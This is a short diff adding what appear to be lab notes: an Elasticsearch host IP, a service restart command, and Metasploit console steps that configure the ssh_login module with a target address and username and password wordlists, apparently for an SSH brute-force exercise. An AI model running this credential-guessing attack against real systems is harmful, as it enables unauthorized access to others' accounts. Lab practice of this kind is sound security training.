@@ -1,0 +1,15 @@
+IP Elastic : 208.8.8.133/24
+
+vmware: systemctl restart elasticsearch-service
+
+-----
+kali
+
+# msfconsole "(metasploit)
+
+# search ssh_login
+# use 0
+# show options
+# set rhosts 20.8.8.133
+# set user_file /home/kali/Desktop/username
+# set pass_file /home/kali/Desktop/pass
